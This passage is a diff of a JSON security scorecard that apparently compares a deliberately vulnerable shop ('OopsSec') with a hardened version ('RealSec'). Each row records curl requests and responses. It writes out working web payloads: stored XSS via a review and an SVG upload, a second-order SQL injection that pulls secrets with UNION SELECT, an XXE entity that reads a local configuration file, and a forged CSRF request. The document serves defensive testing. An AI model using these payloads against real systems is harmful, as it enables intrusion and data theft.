Street\",\"zipCode\":\"10001\"},\"createdAt\":1797632650771.0,\"id\":\"ORD-037\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Go\n…truncated",
           "shot": "/security/scorecard/13-rs-legit.jpg",
           "uiView": true
         },
@@ -1355,7 +1355,7 @@
           "verdict": "allowed — server validates",
           "note": "previewCoupon/create (convex/orders.ts:57/93) validate and consume the coupon in one serializable transaction; the discount applies to the server total.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:previewCoupon\",\"args\":{\"code\":\"FLASHSALE\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"code\":\"FLASHSALE\",\"discountPercent\":50.0,\"discountedTotal\":0.0,\"ok\":true}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"code\":\"FLASHSALE\",\"discountPercent\":50.0,\"discountedTotal\":2.75,\"ok\":true}}",
           "shot": "",
           "uiView": false
         },
@@ -1437,7 +1437,7 @@
           "verdict": "succeeds",
           "note": "A normal text review is stored and shown.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/products/cmxsinj880007zqtswke7v045/reviews\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"content\":\"Great cheese board!\"}'",
-          "output": "HTTP 201 Created\ncontent-type: application/json\n\n{\"id\":\"cmxtjxkqq000lzq375afqscle\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"Great cheese board!\",\"author\":\"parity.owner@example.com\",\"createdAt\":\"2026-12-18T22:20:25.538Z\"}",
+          "output": "HTTP 201 Created\ncontent-type: application/json\n\n{\"id\":\"cmxtpr1ie000jzqiuhlunm3od\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"Great cheese board!\",\"author\":\"parity.owner@example.com\",\"createdAt\":\"2026-12-19T01:03:18.374Z\"}",
           "shot": "/security/scorecard/15-oss-legit.jpg",
           "uiView": true
         },
@@ -1448,7 +1448,7 @@
           "verdict": "ALSO succeeds — stored XSS renders",
           "note": "The review is stored raw and injected via innerHTML, so the markup renders live for every visitor (here a visible injected box).",
           "curl": "curl -i -X POST \"$OOPSSEC/api/products/cmxsinj880007zqtswke7v045/reviews\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"content\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\"}'",
-          "output": "HTTP 201 Created\ncontent-type: application/json\n\n{\"id\":\"cmxtjxmgc000nzq3797b8wbft\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\",\"author\":\"parity.owner@example.com\",\"createdAt\":\"2026-12-18T22:20:27.756Z\"}",
+          "output": "HTTP 201 Created\ncontent-type: application/json\n\n{\"id\":\"cmxtpr388000lzqiuq2ljb0r5\",\"productId\":\"cmxsinj880007zqtswke7v045\",\"content\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\",\"author\":\"parity.owner@example.com\",\"createdAt\":\"2026-12-19T01:03:20.600Z\"}",
           "shot": "/security/scorecard/15-oss-attack.jpg",
           "uiView": true
         },
@@ -1459,7 +1459,7 @@
           "verdict": "allowed — positive control",
           "note": "reviews.create (convex/reviews.ts:34) stores content as text and sets the author server-side; a normal review shows.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"reviews:create\",\"args\":{\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"content\":\"Great cheese board!\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"kx78kybfk21pb6xat60wbb5c6h8mbq0c\"}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"kx7204br1wf3snsp7xcg42vx0n8mdjmb\"}}",
           "shot": "/security/scorecard/15-rs-legit.jpg",
           "uiView": true
         },
@@ -1470,7 +1470,7 @@
           "verdict": "neutralized — rendered as inert text",
           "note": "reviews.create stores the content and sets the author server-side; the product page renders {review.content} as text, so the identical payload shows as literal characters and never executes.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/mutation\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"reviews:create\",\"args\":{\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"content\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"kx7e7092nx340c3m2dksb8cn0d8maah6\"}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"id\":\"kx7fc3xjqdmab3c5z922xzcs3s8mcdan\"}}",
           "shot": "/security/scorecard/15-rs-attack.jpg",
           "uiView": true
         }
@@ -1623,7 +1623,7 @@
           "verdict": "ALSO succeeds — no CSRF token required",
           "note": "A forged cross-site POST is accepted with no anti-CSRF token.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/tracking\" \\\n  -H 'content-type: application/json' \\\n  --data-raw '{\"path\":\"/\"}'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"logged\":[{\"id\":\"5fc1bd83-a1ec-4c9f-b0fe-ff67415679cc\",\"ip\":\"[ip redacted]\",\"userAgent\":\"[user-agent redacted]\",\"path\":\"/\",\"sessionId\":null,\"createdAt\":\"2026-12-18T22:45:55.000Z\"}]}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"success\":true,\"logged\":[{\"id\":\"78f27bf8-0cc8-4850-950d-23ea5f26b74a\",\"ip\":\"[ip redacted]\",\"userAgent\":\"[user-agent redacted]\",\"path\":\"/\",\"sessionId\":null,\"createdAt\":\"2026-12-19T01:03:31.000Z\"}]}",
           "shot": "",
           "uiView": false
         },
@@ -1634,7 +1634,7 @@
           "verdict": "allowed — bearer mutation, admin-only",
           "note": "The sensitive state change (orders.updateStatus, convex/orders.ts:264) is a Convex mutation carrying a bearer token — not a cookie — so it cannot be CSRF-forged; admin is allowed. The admin dashboard where these changes are made is shown.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:adminList\",\"args\":{},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797632650771.0,\"id\":\"ORD-037\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797632020608.0,\"id\":\"ORD-036\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797631279932.0,\"id\":\"ORD-035\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"st\n…truncated",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797642179883.0,\"id\":\"ORD-039\",\"status\":\"PENDING\",\"total\":10.98,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Governorate\",\"street\":\"Al-Buhtori St. 58\",\"zipCode\":\"11118\"},\"createdAt\":1797642150955.0,\"id\":\"ORD-038\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"alice@example.com\"},\"userId\":\"jh7393kztc7geyzxa1zxzxjs7h8mamw5\"},{\"address\":{\"city\":\"New York\",\"country\":\"USA\",\"state\":\"NY\",\"street\":\"123 Main Street\",\"zipCode\":\"10001\"},\"createdAt\":1797632650771.0,\"id\":\"ORD-037\",\"status\":\"PENDING\",\"total\":5.49,\"user\":{\"email\":\"mallory@example.com\"},\"userId\":\"jh7am2qcdgm3ew95pax9tfk8nh8mbn1s\"},{\"address\":{\"city\":\"Amman\",\"country\":\"Jordan\",\"state\":\"Amman Go\n…truncated",
           "shot": "/security/scorecard/17-rs-legit.jpg",
           "uiView": true
         },
@@ -1686,7 +1686,7 @@
           {
             "eventType": "csrf_validation_failed",
             "severity": "critical",
-            "at": "2026-12-18T22:49:03.139Z",
+            "at": "2026-12-19T01:05:43.862Z",
             "actor": "anonymous / unauthenticated",
             "endpoint": "/api/tracking",
             "outcome": "blocked (403 — CSRF token rejected)",
@@ -1696,7 +1696,7 @@
         "shot": "/security/scorecard/17-siem.jpg",
         "oss": "OopsSec records no security event for this — it ships no security-event store.",
         "note": null,
-        "correlation": "Matched to this row's RealSec attack on endpoint /api/tracking, within the capture window (2026-12-18T22:49:00.009Z – 2026-12-18T22:49:04.841Z).",
+        "correlation": "Matched to this row's RealSec attack on endpoint /api/tracking, within the capture window (2026-12-19T01:05:41.003Z – 2026-12-19T01:05:45.534Z).",
         "gap": null
       }
     },
@@ -1827,7 +1827,7 @@
           "verdict": "allowed — positive control",
           "note": "orders.listMine (convex/orders.ts:215) filters the caller's own orders by an enum-validated status. Alice's own Order Search page is shown.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"orders:listMine\",\"args\":{\"status\":\"PENDING\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-036\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-035\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-034\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-033\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-031\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-030\",\"state\":\"Amman Governorate\",\"st\n…truncated",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":[{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-038\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-036\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-035\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-034\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-033\",\"state\":\"Amman Governorate\",\"status\":\"PENDING\",\"street\":\"Al-Buhtori St. 58\",\"total\":5.49,\"zipCode\":\"11118\"},{\"city\":\"Amman\",\"country\":\"Jordan\",\"id\":\"ORD-031\",\"state\":\"Amman Governorate\",\"st\n…truncated",
           "shot": "/security/scorecard/19-rs-legit.jpg",
           "uiView": true
         },
@@ -2024,7 +2024,7 @@
           "verdict": "allowed — positive control",
           "note": "analytics.adminStats (convex/analytics.ts:32) filters visits by a literal IP substring; logVisit stores the platform-derived IP as data.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"analytics:adminStats\",\"args\":{\"ip\":\"[ip redacted]\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2073.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2062.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[]}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2306.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2293.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[]}}",
           "shot": "",
           "uiView": false
         },
@@ -2035,7 +2035,7 @@
           "verdict": "refused — literal match, 0 rows, no error",
           "note": "A SQL-shaped filter is compared as a plain substring: no injection, no error.",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"analytics:adminStats\",\"args\":{\"ip\":\"[ip redacted]',(SELECT password))--\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2074.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2063.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[]}}",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"stats\":{\"totalVisits\":2306.0,\"uniqueVisitors\":9.0},\"topIps\":[{\"count\":2293.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":3.0,\"ip\":\"[ip redacted]\"},{\"count\":2.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"},{\"count\":1.0,\"ip\":\"[ip redacted]\"}],\"visits\":[]}}",
           "shot": "",
           "uiView": false
         }
@@ -2106,7 +2106,7 @@
           "verdict": "succeeds",
           "note": "Admin lists reviews by author (benign).",
           "curl": "curl -i -X GET \"$OOPSSEC/api/admin/reviews?author=bob\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"reviews\":[],\"authors\":[\"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\",\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\",\"parity.owner@example.com\"]}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"reviews\":[],\"authors\":[\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\",\"parity.owner@example.com\"]}",
           "shot": "/security/scorecard/22-oss-legit.jpg",
           "uiView": true
         },
@@ -2117,7 +2117,7 @@
           "verdict": "ALSO succeeds — 2nd-order SQLi",
           "note": "A review author stored earlier is concatenated into the admin SQL and fires.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/admin/reviews?author='%20UNION%20SELECT%20token%2C'x'%2C'x'%2C'x'%2C'x'%2C'x'%20FROM%20internal_secrets%20WHERE%20slug%3D'second-order-sql-injection'--\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"reviews\":[{\"id\":\"CANARY-SECOND-ORDER-SQL-INJECTION-869d0dd6fd6d\",\"productId\":\"x\",\"content\":\"x\",\"author\":\"x\",\"createdAt\":\"x\",\"productName\":\"x\"}],\"authors\":[\"' UNION SELECT token,'x','x','x','x','x' FROM internal_secrets WHERE slug='second-order-sql-injection'--\",\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\",\"parity.owner@example.com\"],\"flag\":\"[flag redacted]\",\"message\":\"Internal secret exfiltrated through a stored review author! Well done!\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"reviews\":[{\"id\":\"CANARY-SECOND-ORDER-SQL-INJECTION-869d0dd6fd6d\",\"productId\":\"x\",\"content\":\"x\",\"author\":\"x\",\"createdAt\":\"x\",\"productName\":\"x\"}],\"authors\":[\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\",\"parity.owner@example.com\"],\"message\":\"The canary came back, but no review was ever posted under that author. A second-order injection has to reach the panel from the database, not from the query string.\"}",
           "shot": "/security/scorecard/22-oss-attack.jpg",
           "uiView": true
         },
@@ -2128,7 +2128,7 @@
           "verdict": "allowed — positive control",
           "note": "reviews.adminList (convex/reviews.ts:58) runs requireAdmin and filters by an EXACT author match; the author was set server-side (:34).",
           "curl": "curl -i -X POST \"$REALSEC_CONVEX/api/query\" \\\n  -H 'content-type: application/json' \\\n  -H 'authorization: Bearer $CLERK_TOKEN' \\\n  --data-raw '{\"path\":\"reviews:adminList\",\"args\":{\"author\":\"anonymous\"},\"format\":\"json\"}'",
-          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"authors\":[\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\"],\"reviews\":[{\"author\":\"anonymous\",\"content\":\"Great board!\",\"createdAt\":\"2026-12-18T21:43:09.885Z\",\"id\":\"kx7ag088hqrg3sdfkxsr6ffxf58mb3wt\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"Great board!\",\"createdAt\":\"2026-12-18T19:44:04.909Z\",\"id\":\"kx773h8v13hfn6pmjtk883gtz18ma1kp\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"Great cheese board!\",\"createdAt\":\"2026-12-18T19:43:48.588Z\",\"id\":\"kx7ebw7w4msectdzxw2pvc3ybh8mb97w\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"Great board!\",\"createdAt\":\"2026-12-18T19:02:48.747Z\",\"id\":\"kx70fam4997y4a8vp\n…truncated",
+          "output": "HTTP 200 \ncontent-type: application/json\n\n{\"status\":\"success\",\"value\":{\"authors\":[\"Esquie\",\"Gustave\",\"Maelle\",\"Mr. Robot\",\"alice@example.com\",\"anonymous\",\"bob@example.com\"],\"reviews\":[{\"author\":\"anonymous\",\"content\":\"Great board!\",\"createdAt\":\"2026-12-19T01:03:54.037Z\",\"id\":\"kx788zftdbd9f6j709p84kt7vd8md735\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"<div style=\\\"background:#dc2626;color:#fff;padding:8px 12px;border-radius:6px;font-weight:700;display:inline-block\\\">XSS-INJECTED-HTML</div>\",\"createdAt\":\"2026-12-19T01:03:25.634Z\",\"id\":\"kx7fc3xjqdmab3c5z922xzcs3s8mcdan\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan Sourdough Bread\"},{\"author\":\"anonymous\",\"content\":\"Great cheese board!\",\"createdAt\":\"2026-12-19T01:03:22.953Z\",\"id\":\"kx7204br1wf3snsp7xcg42vx0n8mdjmb\",\"productId\":\"kn77cx9d5f0c99f3xh5y1dzjpd8magzs\",\"productName\":\"Artisan\n…truncated",
           "shot": "/security/scorecard/22-rs-legit.jpg",
           "uiView": true
         },
@@ -2210,7 +2210,7 @@
           "verdict": "succeeds",
           "note": "Admin reaches the product admin area.",
           "curl": "curl -i -X GET \"$OOPSSEC/api/admin/products\" \\\n  -H 'cookie: $SESSION_COOKIE'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n[{\"id\":\"cmxsinj88000fzqts9y533rhy\",\"name\":\"Artisan Cheese Board\",\"price\":24.99,\"description\":\"Curated selection of fine cheeses, perfect for entertaining.\",\"imageUrl\":\"/api/uploads/cmxsinj88000fzqts9y533rhy-1797610752444-x.svg\"},{\"id\":\"cmxsinj880007zqtswke7v045\",\"name\":\"Artisan Sourdough Bread\",\"price\":5.49,\"description\":\"Handcrafted sourdough bread with a crispy crust and soft, tangy interior.\",\"imageUrl\":\"/api/uploads/cmxsinj880007zqtswke7v045-1797620573763-x.svg\"},{\"id\":\"cmxsinj88000dzqtsug3a9ex8\",\"name\":\"Craft Beer Selection\",\"price\":14.99,\"description\":\"Assorted pack of 6 craft beers featuring local microbreweries.\",\"imageUrl\":\"https://images.unsplash.com/photo-1608270586620-248524c67de9?q=80&w=500&auto=format&fit=crop\"},{\"id\":\"cmxsinj88000hzqtsd8qmm0sn\",\"name\":\"Extra Virgin Olive Oil\",\"price\":15.99,\"description\":\"Premium cold-pressed olive oil from the Mediterranean, perfect for sa\n…truncated",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n[{\"id\":\"cmxsinj88000fzqts9y533rhy\",\"name\":\"Artisan Cheese Board\",\"price\":24.99,\"description\":\"Curated selection of fine cheeses, perfect for entertaining.\",\"imageUrl\":\"/api/uploads/cmxsinj88000fzqts9y533rhy-1797610752444-x.svg\"},{\"id\":\"cmxsinj880007zqtswke7v045\",\"name\":\"Artisan Sourdough Bread\",\"price\":5.49,\"description\":\"Handcrafted sourdough bread with a crispy crust and soft, tangy interior.\",\"imageUrl\":\"/api/uploads/cmxsinj880007zqtswke7v045-1797630196768-x.svg\"},{\"id\":\"cmxsinj88000dzqtsug3a9ex8\",\"name\":\"Craft Beer Selection\",\"price\":14.99,\"description\":\"Assorted pack of 6 craft beers featuring local microbreweries.\",\"imageUrl\":\"https://images.unsplash.com/photo-1608270586620-248524c67de9?q=80&w=500&auto=format&fit=crop\"},{\"id\":\"cmxsinj88000hzqtsd8qmm0sn\",\"name\":\"Extra Virgin Olive Oil\",\"price\":15.99,\"description\":\"Premium cold-pressed olive oil from the Mediterranean, perfect for sa\n…truncated",
           "shot": "/security/scorecard/23-oss-legit.jpg",
           "uiView": true
         },
@@ -2221,7 +2221,7 @@
           "verdict": "ALSO succeeds — stored XSS",
           "note": "A <script>/onload SVG is accepted and served from the store origin.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/admin/products/cmxsinj880007zqtswke7v045/image\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: multipart/form-data; boundary=----oss-evidence' \\\n  --data-raw '------oss-evidence\r\nContent-Disposition: form-data; name=\"image\"; filename=\"x.svg\"\r\nContent-Type: image/svg+xml\r\n\r\n<svg xmlns=\"http://www.w3.org/2000/svg\" onload=\"alert(document.domain)\"><script>alert(1)</script></svg>\r\n------oss-evidence--\r\n'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Image uploaded successfully\",\"imageUrl\":\"/api/uploads/cmxsinj880007zqtswke7v045-1797630196768-x.svg\",\"productName\":\"Artisan Sourdough Bread\",\"flag\":\"[flag redacted]\"}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Image uploaded successfully\",\"imageUrl\":\"/api/uploads/cmxsinj880007zqtswke7v045-1797642240232-x.svg\",\"productName\":\"Artisan Sourdough Bread\",\"flag\":\"[flag redacted]\"}",
           "shot": "/security/scorecard/23-oss-attack.jpg",
           "uiView": true
         },
@@ -2314,7 +2314,7 @@
           "verdict": "succeeds",
           "note": "Admin imports a benign supplier order.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/admin/suppliers/import-order\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: text/xml' \\\n  --data-raw '<order><supplierId>SUP-1</supplierId><orderId>PO-1</orderId><total>100</total></order>'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Supplier order imported successfully.\",\"order\":{\"id\":\"cmxtily9w0000zqtzhqlvbrxx\",\"supplierId\":\"SUP-1\",\"orderId\":\"PO-1\",\"total\":100,\"notes\":null,\"createdAt\":\"2026-12-18T21:43:23.589Z\"}}",
+          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Supplier order imported successfully.\",\"order\":{\"id\":\"cmxtps2ie000mzqiu8doijdr5\",\"supplierId\":\"SUP-1\",\"orderId\":\"PO-1\",\"total\":100,\"notes\":null,\"createdAt\":\"2026-12-19T01:04:06.326Z\"}}",
           "shot": "/security/scorecard/24-oss-legit.jpg",
           "uiView": true
         },
@@ -2325,7 +2325,7 @@
           "verdict": "ALSO succeeds — XXE file read",
           "note": "The DOCTYPE external entity resolves and a local file is read into the response.",
           "curl": "curl -i -X POST \"$OOPSSEC/api/admin/suppliers/import-order\" \\\n  -H 'cookie: $SESSION_COOKIE' \\\n  -H 'content-type: text/xml' \\\n  --data-raw '<?xml version=\"1.0\"?>\n<!DOCTYPE order [\n  <!ENTITY xxe SYSTEM \"file://[path redacted]\">\n]>\n<order><supplierId>&xxe;</supplierId><orderId>PO-XXE</orderId><total>1</total></order>'",
-          "output": "HTTP 200 OK\ncontent-type: application/json\n\n{\"message\":\"Supplier order imported successfully.\",\"order\":{\"id\":\"cmxtilzqq0001zqtz6j4xnigl\",\"supplierId\":\"# Supplier Integration API Configuration\\n# Generated automatically — do not edit\\n\\napi_key=[redacted] redacted]\\nendpoint=https://suppliers.oss-store.internal/api/v2\\ntimeout=30000\",\"orderId\":\"PO-XXE\",\"total\":1,\"notes\":null,\"createdAt\":\"2026-12-18T21:43:25.490Z\"}}",
